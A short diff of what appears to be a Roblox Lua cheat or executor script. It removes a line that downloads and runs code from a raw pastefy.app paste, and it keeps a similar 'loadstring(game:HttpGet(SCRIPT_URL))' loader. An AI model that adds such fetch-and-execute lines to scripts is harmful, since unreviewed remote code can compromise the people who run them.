@@ -386,10 +386,6 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
-
-    task.wait(1)
-
     local ok, factory = pcall(function()
         return loadstring(game:HttpGet(SCRIPT_URL))()
     end)
